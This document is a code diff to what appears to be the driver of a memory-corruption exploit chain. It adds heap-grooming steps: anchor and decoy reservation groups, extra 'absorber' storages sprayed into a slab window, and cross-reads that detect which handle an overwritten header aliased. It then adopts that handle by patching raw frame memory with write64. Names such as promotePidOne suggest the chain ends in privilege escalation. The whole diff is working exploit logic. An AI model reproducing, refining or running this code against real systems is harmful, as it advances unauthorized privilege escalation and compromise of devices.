@@ -28,7 +28,13 @@ import {
     prepareDirectAliasState,
     installDirectPin,
     installCacheAlias,
-    openPrePinConditioning
+    openPrePinConditioning,
+    openCandidateAnchor,
+    closeCandidateAnchor,
+    openAnchorDecoy,
+    closeAnchorDecoy,
+    discardAnchorDecoy,
+    openAliasAbsorber
 } from "./core/steps/alias.mjs";
 import {cleanupRegimeDrain, runRegimeGate} from "./core/steps/regime.mjs";
 import {
@@ -88,20 +94,27 @@ const {
     beginAllocationTracking,
     calibrateSystemTickFrequency,
     checkWindow,
+    closeHandle,
     endAllocationTracking,
     extractRoleTimings,
     formatTickHz,
+    frameArgSlot,
     freeTrackedAllocations,
     readAllocationCounters,
+    write64,
 } = coreRuntime;
 
 /*
- * Attempts a production run may spend: one per burst entry. The sweep is six sizes (0 to 5 pages
- * held, runs of two to seven pages). A run that reads six full shorts has proven Z >= 8, where
- * the calibrated aim cannot reach.
+ * Attempts a production run may spend. The anchor geometry makes every attempt fire the same
+ * fixed 0x670 shot; clean misses spend the stock-rescue attempts on extra absorbers.
  */
-const BASE_ATTEMPTS = 6;
+const BASE_ATTEMPTS = 3;
 const RETRY_PAUSE_MS = 100;
+
+/* Extra absorber storages a rescue attempt may open inside the anchor window. */
+const STOCK_RESCUE_MAX_EXTRAS = 5;
+const STOCK_RESCUE_EXTRAS_STEP = 3;
+const CLASS55_SLAB_CHUNKS = 5;
 
 // ----- Entry point -----
 
@@ -162,6 +175,8 @@ export async function run() {
         pinCostReference: null,
         /* The safe shot plan, resolved once per run; null keeps the calibrated aim. */
         shotPlan: null,
+        /* Extra absorber storages armed by a clean miss; kept across attempts like the pin cost. */
+        stockRescueExtras: 0,
         /* The attempt that ended the loop, read once after it returns for the run summary. */
         lastAttemptResult: null
     };
@@ -467,8 +482,32 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
             return;
         }
 
+        /*
+         * A clean miss whose witnesses all stayed unchanged is the silhouette of a class-51
+         * stock outside the handled range. The next attempt opens extra absorber storages
+         * inside the anchor window, with a decoy group below the anchor.
+         */
+        if (isStockRescueMiss(result)) {
+            const currentExtras = Number(runControl.stockRescueExtras) || 0;
+            const nextExtras = Math.min(currentExtras + STOCK_RESCUE_EXTRAS_STEP,
+                                        STOCK_RESCUE_MAX_EXTRAS);
+
+            if (nextExtras > currentExtras) {
+                runControl.stockRescueExtras = nextExtras;
+                await log("Stock rescue: clean miss with no witness aliased; the next attempt opens " +
+                    nextExtras + " extra absorber storage(s) inside the anchor window and holds a decoy group below the anchor.");
+            }
+        }
+
         await waitMs(RETRY_PAUSE_MS);
     }
+}
+
+/** A clean miss whose witnesses stayed unchanged can be a class-51 stock outside the handled range. */
+function isStockRescueMiss(result) {
+    return result.aliasReadbackState === "original" &&
+        result.aliasReadbackMiss === "total" &&
+        !result.aliasSwapTarget;
 }
 
 function accumulateRunTotals(runTotals, result) {
@@ -1020,15 +1059,105 @@ async function prepareCandidatePhase(ctx) {
 
     const candidateReady = true;
     const workerStateSafe = ctx.workerStateSafe === true;
+    const rescueExtras = clampStockRescueExtras(ctx.runControl?.stockRescueExtras);
+    const rescueMode = rescueExtras > 0;
 
-    const candidate = await prepareCandidateStorage({
-        config, helpers: ctx.helpers,
-        candidateReady,
+    ctx.attemptState.stockRescueExtras = rescueExtras;
+
+    let decoy = null;
+    let openStorages = countContentStoragesOpen(handles);
+
+    if (rescueMode) {
+        const openedDecoy = await openAnchorDecoy({
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession
+        });
+
+        if (openedDecoy.ok === true) {
+            decoy = {group: openedDecoy.group, released: false};
+            await log("Anchor decoy: one reservation group held below the anchor for the class-55 slab carve.");
+        } else {
+            await log("Anchor decoy: open failed (" + (openedDecoy.error || "unknown") +
+                "); the rescue attempt continues without the decoy.");
+        }
+    }
+
+    const anchor = await openCandidateAnchor({
         pktBuf: ctx.pktBuf,
-        rootSession: handles.rootSession,
-        storageHandle: handles.storageHandle,
-        workerStateSafe
+        rootSession: handles.rootSession
     });
+
+    if (!anchor.ok) {
+        if (decoy && !decoy.released) {
+            decoy.released = true;
+            discardAnchorDecoy(decoy.group, ctx.pktBuf);
+        }
+
+        await log("Candidate anchor failed: " + anchor.error);
+        await stopWithCleanup(ctx, {
+            reason: "Candidate anchor reservation group failed; skipping the candidate open.",
+            workerStateSafe
+        });
+        return false;
+    }
+
+    ctx.attemptState.anchorGroups = anchor.groups.length;
+
+    let candidate;
+
+    try {
+        const absorber = await openAliasAbsorber({
+            helpers: ctx.helpers,
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession
+        });
+
+        ctx.absorber = absorber;
+        handles.absorberHandle = absorber.handle || 0;
+
+        if (absorber.handle) {
+            openStorages++;
+        }
+
+        if (absorber.ok) {
+            ctx.attemptState.absorberPrimeHex = absorber.primeHex;
+        } else {
+            await log("Absorber storage: " + (absorber.handle ? "not primed" : "open failed") +
+                " (" + absorber.error + "); continuing without it.");
+        }
+
+        if (rescueMode) {
+            if (absorber.carved && isVerboseLogging()) {
+                await verboseLog("Absorber storage: rescue mode keeps the carved absorber open as a witness.");
+            }
+        } else if (absorber.carved) {
+            await releaseCarvedAbsorber(ctx);
+        }
+
+        if (rescueMode) {
+            openStorages = await openRescueAbsorbers(ctx, rescueExtras, openStorages, decoy);
+        }
+
+        ctx.attemptState.absorberWitnesses = collectAbsorberWitnesses(ctx);
+
+        await releaseDecoyBeforeSixthOpen(ctx, decoy, openStorages);
+
+        candidate = await prepareCandidateStorage({
+            config, helpers: ctx.helpers,
+            candidateReady,
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession,
+            storageHandle: handles.storageHandle,
+            workerStateSafe
+        });
+    } finally {
+        if (decoy && !decoy.released) {
+            decoy.released = true;
+            discardAnchorDecoy(decoy.group, ctx.pktBuf);
+        }
+
+        await closeCandidateAnchor(anchor.groups, ctx.pktBuf);
+    }
 
     ctx.candidate = candidate;
 
@@ -1038,6 +1167,7 @@ async function prepareCandidatePhase(ctx) {
      */
     ctx.attemptState.candidateOpenCounters = candidate?.openCounters || null;
     ctx.attemptState.baselinesOpenCounters = candidate?.baselinesCounters || null;
+    ctx.attemptState.storagePrimeHex = candidate?.storagePrimeHex || null;
 
     await logMilestone(createCandidateStorageMessage(candidate));
 
@@ -1061,6 +1191,11 @@ async function prepareCandidatePhase(ctx) {
         }
     }
 
+    if (candidate?.storagePrimeCounters && isVerboseLogging()) {
+        await verboseLog("OPEN: label=storage-reprime" +
+            formatOpenFootprint(candidate.storagePrimeCounters.before, candidate.storagePrimeCounters.after));
+    }
+
     handles.candidateHandle = candidate?.candidateHandle || 0;
 
     if (!isCandidateStorageSetupUnqualified(candidate)) {
@@ -1072,6 +1207,130 @@ async function prepareCandidatePhase(ctx) {
         workerStateSafe
     });
     return false;
+}
+
+/**
+ * Close the absorber when it carved the class-51 slab above the anchor, returning chunk 0 to
+ * the slab so the candidate takes it.
+ */
+async function releaseCarvedAbsorber(ctx) {
+    const handle = ctx.handles.absorberHandle;
+
+    if (!handle) {
+        return;
+    }
+
+    const result = Number(closeHandle(handle)) >>> 0;
+
+    ctx.handles.absorberHandle = 0;
+    ctx.attemptState.absorberPrimeHex = null;
+
+    if (isVerboseLogging()) {
+        await verboseLog("Absorber storage: carved the class-51 slab, closed so the candidate takes chunk 0 · result=" +
+            formatCode(result) + ".");
+    }
+}
+
+function clampStockRescueExtras(value) {
+    if (!Number.isInteger(value)) {
+        return 0;
+    }
+
+    return Math.max(0, Math.min(value, STOCK_RESCUE_MAX_EXTRAS));
+}
+
+/** Build the absorber witness list the post-copy cross-read walks: the primed handles only. */
+function collectAbsorberWitnesses(ctx) {
+    const witnesses = [];
+    const handle = ctx.handles.absorberHandle;
+    const primeHex = ctx.attemptState.absorberPrimeHex;
+
+    if (handle && primeHex) {
+        witnesses.push({handle, primeHex, label: "absorber"});
+    }
+
+    if (Array.isArray(ctx.attemptState.extraAbsorberWitnesses)) {
+        witnesses.push(...ctx.attemptState.extraAbsorberWitnesses);
+    }
+
+    return witnesses;
+}
+
+/** Content storages already open when the candidate phase starts. */
+function countContentStoragesOpen(handles) {
+    let count = 0;
+
+    if (handles.storageHandle) {
+        count++;
+    }
+
+    if (handles.auxiliaryStorageHandle) {
+        count++;
+    }
+
+    if (handles.pinHandle) {
+        count++;
+    }
+
+    return count;
+}
+
+/** Release the decoy group just before the sixth content storage open. */
+async function releaseDecoyBeforeSixthOpen(ctx, decoy, opensDone) {
+    if (!decoy || decoy.released || opensDone < CLASS55_SLAB_CHUNKS) {
+        return;
+    }
+
+    decoy.released = true;
+    await closeAnchorDecoy(decoy.group, ctx.pktBuf);
+}
+
+/** Open the extra absorbers a stock rescue attempt spends inside the anchor window. */
+async function openRescueAbsorbers(ctx, extraCount, opensDone = 0, decoy = null) {
+    const handles = ctx.handles;
+
+    if (!Array.isArray(handles.extraAbsorberHandles)) {
+        handles.extraAbsorberHandles = [];
+    }
+
+    if (!Array.isArray(ctx.attemptState.extraAbsorberWitnesses)) {
+        ctx.attemptState.extraAbsorberWitnesses = [];
+    }
+
+    for (let index = 1; index <= extraCount; index++) {
+        await releaseDecoyBeforeSixthOpen(ctx, decoy, opensDone);
+
+        const extra = await openAliasAbsorber({
+            helpers: ctx.helpers,
+            pktBuf: ctx.pktBuf,
+            rootSession: handles.rootSession
+        });
+
+        if (extra.handle) {
+            handles.extraAbsorberHandles.push(extra.handle);
+            opensDone++;
+        }
+
+        if (extra.ok && extra.primeHex) {
+            ctx.attemptState.extraAbsorberWitnesses.push({
+                handle: extra.handle,
+                primeHex: extra.primeHex,
+                label: "absorber-" + (index + 1)
+            });
+        } else {
+            await log("Rescue absorber " + (index + 1) + ": " +
+                (extra.handle ? "not primed" : "open failed") +
+                " (" + extra.error + "); continuing without it.");
+        }
+
+        if (isVerboseLogging()) {
+            await verboseLog("Rescue absorber " + (index + 1) +
+                ": carved=" + (extra.carved ? "yes" : "no") +
+                " · handle=" + formatCode(extra.handle || 0) + ".");
+        }
+    }
+
+    return opensDone;
 }
 
 /**
@@ -1172,7 +1431,35 @@ async function prepareDirectPinPhase(ctx) {
     }
 
     await logMilestone("Pin qualified before the candidate storage.");
+    await primePinAliasEntry(ctx);
     return true;
+}
+
+/** Prime the pin's offset-0 block so a header landing in its array is a usable alias witness. */
+async function primePinAliasEntry(ctx) {
+    const pinHandle = ctx.handles.pinHandle;
+
+    if (!pinHandle) {
+        return;
+    }
+
+    const prime = ctx.helpers.primeStorageOffsetZero({storageHandle: pinHandle});
+
+    if (prime?.ok === true) {
+        ctx.attemptState.pinPrimeHex = prime.hex;
+
+        if (isVerboseLogging()) {
+            await verboseLog("Pin storage prime: bytes=" + prime.hex + ".");
+        }
+
+        return;
+    }
+
+    ctx.attemptState.pinPrimeHex = null;
+
+    if (isVerboseLogging()) {
+        await verboseLog("Pin storage prime: failed · detail=" + (prime?.detail || "unknown") + ".");
+    }
 }
 
 /**
@@ -1336,6 +1623,15 @@ function decideNextShot(runControl, result) {
     }
 
     if (decision.action === "stop") {
+        /*
+         * The last rung gets the same confirmation as any climb: one transient short is one
+         * measurement, so a single clean miss does not end the boot before the rung repeats.
+         */
+        if (!streak.confirmed && plan.shorts > 0) {
+            return {action: "hold", message: "Safe shot read back short on " + shotLabel +
+                " (" + plan.shorts + "/" + (plan.confirmations || 1) + " confirmations): the rung stays until the short repeats, because one attempt is one measurement and the layout can move between them."};
+        }
+
         return {action: "stop", message: "Safe shot read back short on " + shotLabel +
             " and no rung is left: every planned shape missed, so the wave stopped instead of " +
             "aiming longer. State is safe to restart."};
@@ -1937,7 +2233,7 @@ async function promotePidOne(ctx) {
         domainSession: handles.domainSession,
         keepDomainSessionOpen: true,
         extentTriggerHandle: handles.extentTriggerHandle,
-        extraStorages: handles.extraStorages,
+        extraStorages: cleanupExtraStorages(handles),
         pinHandle: handles.pinHandle,
         rootClones: handles.rootClones,
         rootSession: handles.rootSession,
@@ -2024,7 +2320,7 @@ async function retireAndRunFinalCleanup(ctx) {
         retainedEndpointActive: retired.addressCopy.retainedEndpointActive,
         domainSession: handles.domainSession,
         extentTriggerHandle: handles.extentTriggerHandle,
-        extraStorages: handles.extraStorages,
+        extraStorages: cleanupExtraStorages(handles),
         pinHandle: handles.pinHandle,
         rootClones: handles.rootClones,
         rootSession: handles.rootSession,
@@ -2115,7 +2411,7 @@ async function stopWithCleanup(ctx, {
         retainedEndpointActive: Boolean(finalAddressCopy.retainedEndpointActive),
         domainSession: domainSession || handles?.domainSession || null,
         extentTriggerHandle: handles?.extentTriggerHandle || 0,
-        extraStorages: handles?.extraStorages || [],
+        extraStorages: cleanupExtraStorages(handles),
         pinHandle: handles?.pinHandle || 0,
         rootClones: handles?.rootClones || [],
         rootSession: handles?.rootSession || 0,
@@ -2542,10 +2838,40 @@ async function confirmAliasReadback(ctx, alias) {
     }
 
     if (readback.state === "aliased") {
+        await closeUnusedAliasHandles(ctx);
         return true;
     }
 
     await logStorageAliasCrossRead(ctx);
+    await logPinAliasCrossRead(ctx);
+    await logAbsorberAliasCrossRead(ctx);
+
+    /*
+     * An intact candidate array says nothing about the slab above the anchor: when the
+     * class-51 stock ran out before the absorber, pin, or primary storage, chunk 0 of that
+     * slab belonged to that handle and the header landed in its array. Continue on the
+     * witness the cross-read found.
+     */
+    const swapTarget = ctx.helpers.pickAliasSwapTarget(ctx.attemptState.pinAliasCrossRead,
+                                                       ctx.attemptState.absorberAliasCrossReads,
+                                                       ctx.attemptState.storageAliasCrossRead);
+
+    if (swapTarget) {
+        if (await applyAliasSwap(ctx, swapTarget)) {
+            await closeUnusedAliasHandles(ctx);
+            return true;
+        }
+
+        await log("Alias swap could not take the " + swapTarget +
+            " witness; stopping without closing a mutated handle.");
+        await stopWithCleanup(ctx, {
+            reason: "The alias witness could not be adopted after the swap failed.",
+            candidateCacheNeedsRetirement:
+                Boolean(alias?.candidateCacheNeedsRetirement),
+            workerStateSafe: alias?.workerStateSafe === true
+        });
+        return false;
+    }
 
     /*
      * The readback compares 16 bytes per block, so a copy that landed one descriptor away
@@ -2606,11 +2932,18 @@ function formatAliasProbeLine(probe) {
  * a copy that changed a different entry.
  */
 async function logStorageAliasCrossRead(ctx) {
+    const storageHandle = ctx.handles.storageHandle;
+    const primeHex = ctx.candidate?.storagePrimeHex;
+
+    if (!storageHandle || !primeHex) {
+        return;
+    }
+
     const cross = ctx.helpers.inspectStorageAliasCrossRead({
         config: ctx.config,
-        storageHandle: ctx.handles.storageHandle,
+        storageHandle,
         aliasControlHex: ctx.candidate.aliasControlHex,
-        primeHex: ctx.candidate.primeHex
+        primeHex
     });
 
     ctx.attemptState.storageAliasCrossRead = cross.state;
@@ -2620,10 +2953,224 @@ async function logStorageAliasCrossRead(ctx) {
     }
 }
 
-function formatAliasCrossReadDetails(cross) {
-    return "Storage handle cross-read: state=" + cross.state +
+function formatAliasCrossReadDetails(cross, label = "Storage handle cross-read") {
+    return label + ": state=" + cross.state +
         " · bytes=" + (cross.readbackHex || "unavailable") +
         (cross.detail ? " · " + cross.detail : "") + ".";
+}
+
+/** Ask the pin handle what it sees at the alias offset. */
+async function logPinAliasCrossRead(ctx) {
+    const pinHandle = ctx.handles.pinHandle;
+    const primeHex = ctx.attemptState.pinPrimeHex;
+
+    if (!pinHandle || !primeHex) {
+        return;
+    }
+
+    const cross = ctx.helpers.inspectStorageAliasCrossRead({
+        config: ctx.config,
+        storageHandle: pinHandle,
+        aliasControlHex: ctx.candidate.aliasControlHex,
+        primeHex
+    });
+
+    ctx.attemptState.pinAliasCrossRead = cross.state;
+
+    if (isVerboseLogging()) {
+        await verboseLog(formatAliasCrossReadDetails(cross, "Pin handle cross-read"));
+    }
+}
+
+/** Ask each absorber witness what it sees at the alias offset. */
+async function logAbsorberAliasCrossRead(ctx) {
+    const witnesses = Array.isArray(ctx.attemptState.absorberWitnesses)
+        ? ctx.attemptState.absorberWitnesses : [];
+    const states = [];
+
+    for (const witness of witnesses) {
+        if (!witness?.handle || !witness.primeHex) {
+            states.push(null);
+            continue;
+        }
+
+        const cross = ctx.helpers.inspectStorageAliasCrossRead({
+            config: ctx.config,
+            storageHandle: witness.handle,
+            aliasControlHex: ctx.candidate.aliasControlHex,
+            primeHex: witness.primeHex
+        });
+
+        states.push(cross.state);
+
+        if (isVerboseLogging()) {
+            const label = witness.label === "absorber" ? "Absorber handle cross-read" :
+                "Absorber handle cross-read (" + witness.label + ")";
+            await verboseLog(formatAliasCrossReadDetails(cross, label));
+        }
+    }
+
+    ctx.attemptState.absorberAliasCrossReads = states;
+    ctx.attemptState.absorberAliasCrossRead = states.length ? states[0] : null;
+}
+
+/** The absorber witness whose cross-read answered aliased, in witness order. */
+function findAliasedAbsorberWitness(ctx) {
+    const witnesses = Array.isArray(ctx.attemptState.absorberWitnesses)
+        ? ctx.attemptState.absorberWitnesses : [];
+    const states = Array.isArray(ctx.attemptState.absorberAliasCrossReads)
+        ? ctx.attemptState.absorberAliasCrossReads : [];
+
+    for (let index = 0; index < witnesses.length; index++) {
+        if (states[index] === "aliased" && witnesses[index]?.handle) {
+            return witnesses[index];
+        }
+    }
+
+    return null;
+}
+
+/** Continue the chain on the primed handle whose descriptor array took the header. */
+async function applyAliasSwap(ctx, target) {
+    const handles = ctx.handles;
+    let swappedHandle = 0;
+
+    if (target === "pin") {
+        swappedHandle = handles.pinHandle;
+    } else if (target === "absorber") {
+        const witness = findAliasedAbsorberWitness(ctx);
+
+        if (witness) {
+            swappedHandle = witness.handle;
+        }
+    } else if (target === "storage") {
+        swappedHandle = handles.storageHandle;
+    }
+
+    if (!swappedHandle) {
+        return false;
+    }
+
+    let storageReplacement = 0;
+
+    if (target === "storage") {
+        storageReplacement = handles.auxiliaryStorageHandle;
+
+        if (!storageReplacement) {
+            await log("Alias swap: refused; the auxiliary storage that would take over the control reads is closed.");
+            return false;
+        }
+
+        if (!redirectBottleneckHandle(ctx, storageReplacement)) {
+            await log("Alias swap: refused; the bottleneck frame could not take the auxiliary handle.");
+            return false;
+        }
+    }
+
+    handles.originalCandidateHandle = handles.candidateHandle;
+    handles.candidateHandle = swappedHandle;
+
+    if (target === "pin") {
+        handles.pinHandle = 0;
+    } else if (target === "absorber") {
+        clearAbsorberSlot(handles, swappedHandle);
+    } else {
+        handles.storageHandle = storageReplacement;
+        handles.auxiliaryStorageHandle = 0;
+    }
+
+    ctx.attemptState.aliasSwapTarget = target;
+    ctx.attemptState.aliasReadbackState = "aliased";
+    ctx.attemptState.aliasReadbackMiss = "hit";
+    ctx.attemptState.aliasLandingSlot = 0;
+    ctx.attemptState.aliasProbe = {...ctx.attemptState.aliasProbe, afterCopy: "aliased"};
+
+    if (target === "storage") {
+        await log("Alias swap: the header landed in the primary storage array, so the chain continues on it as the candidate; the auxiliary storage takes over the control reads.");
+    } else {
+        await log("Alias swap: the header landed in the " + target +
+            " array, so the chain continues on the " + target + " handle.");
+    }
+
+    return true;
+}
+
+function clearAbsorberSlot(handles, swappedHandle) {
+    if (handles.absorberHandle === swappedHandle) {
+        handles.absorberHandle = 0;
+        return;
+    }
+
+    if (Array.isArray(handles.extraAbsorberHandles)) {
+        handles.extraAbsorberHandles = handles.extraAbsorberHandles.map(handle =>
+            handle === swappedHandle ? 0 : handle);
+    }
+}
+
+/** Point role 1's send at the replacement handle in the raw frames and reset backups. */
+function redirectBottleneckHandle(ctx, replacementHandle) {
+    const waves = ctx.waves;
+    const waveData = waves?.waveData;
+    const sendIndex = waves?.sendIndices?.[1];
+    const frame = waveData?.frames?.[1];
+
+    if (!frame || !replacementHandle || !Number.isInteger(sendIndex) || sendIndex < 0) {
+        return false;
+    }
+
+    const slot = frameArgSlot(frame.frame, frame.count, sendIndex, 0);
+    const offset = slot - frame.frame;
+
+    write64(slot, BigInt(replacementHandle));
+
+    const backup = waveData.backups?.[1];
+
+    if (backup) {
+        write64(backup + offset, BigInt(replacementHandle));
+    }
+
+    return true;
+}
+
+/** Close the anchor-window handles the confirmed alias does not use. */
+async function closeUnusedAliasHandles(ctx) {
+    const handles = ctx.handles;
+    const targets = [];
+    const add = (handle, label) => {
+        if (handle) {
+            targets.push({handle, label});
+        }
+    };
+
+    add(handles.originalCandidateHandle, "candidate");
+    add(handles.absorberHandle, "absorber");
+
+    if (Array.isArray(handles.extraAbsorberHandles)) {
+        for (let index = 0; index < handles.extraAbsorberHandles.length; index++) {
+            add(handles.extraAbsorberHandles[index], "rescue absorber " + (index + 2));
+        }
+    }
+
+    const closed = new Set();
+
+    for (const target of targets) {
+        if (closed.has(target.handle)) {
+            continue;
+        }
+
+        closed.add(target.handle);
+
+        const result = Number(closeHandle(target.handle)) >>> 0;
+
+        if (isVerboseLogging()) {
+            await verboseLog("Alias handles: closed the unused " + target.label +
+                " storage · result=" + formatCode(result) + ".");
+        }
+    }
+
+    handles.originalCandidateHandle = 0;
+    handles.absorberHandle = 0;
+    handles.extraAbsorberHandles = [];
 }
 
 function formatReleaseSetupDetails(releaseSetup) {
@@ -2790,6 +3337,17 @@ function createAttemptState() {
         classPageBursts: null,
         threadFreezeNodes: 0,
         storageAliasCrossRead: null,
+        pinAliasCrossRead: null,
+        absorberAliasCrossRead: null,
+        absorberAliasCrossReads: [],
+        aliasSwapTarget: null,
+        pinPrimeHex: null,
+        storagePrimeHex: null,
+        absorberPrimeHex: null,
+        absorberWitnesses: [],
+        extraAbsorberWitnesses: [],
+        anchorGroups: 0,
+        stockRescueExtras: 0,
         pinWaves: 0,
         pinStateAfter: null,
         candidateOpenCounters: null,
@@ -3108,6 +3666,34 @@ function getTemporaryHandleForCleanup(handles) {
     }
 
     return handles?.temporaryHandle || 0;
+}
+
+/** The neighbour storages plus the anchor-window handles that stay open for cleanup. */
+function cleanupExtraStorages(handles) {
+    const extra = [];
+    const push = handle => {
+        if (handle && !extra.includes(handle)) {
+            extra.push(handle);
+        }
+    };
+
+    if (Array.isArray(handles?.extraStorages)) {
+        for (const handle of handles.extraStorages) {
+            push(handle);
+        }
+    }
+
+    push(handles?.absorberHandle);
+
+    if (Array.isArray(handles?.extraAbsorberHandles)) {
+        for (const handle of handles.extraAbsorberHandles) {
+            push(handle);
+        }
+    }
+
+    push(handles?.originalCandidateHandle);
+
+    return extra;
 }
 
 function queueVerbosityMessage(runControl, message) {
